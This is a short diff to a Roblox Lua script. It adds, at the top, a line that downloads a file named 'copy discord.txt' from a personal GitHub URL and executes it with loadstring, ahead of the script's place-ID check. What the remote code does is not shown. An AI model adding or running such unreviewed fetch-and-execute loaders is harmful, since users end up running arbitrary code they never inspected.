@@ -1,3 +1,7 @@
+loadstring(game:HttpGet("https://raw.githubusercontent.com/danir563/Main/refs/heads/main/copy%20discord.txt"))()
+
+task.wait(2)
+
 local gameId = game.PlaceId
 
 if gameId == 17625359962 then
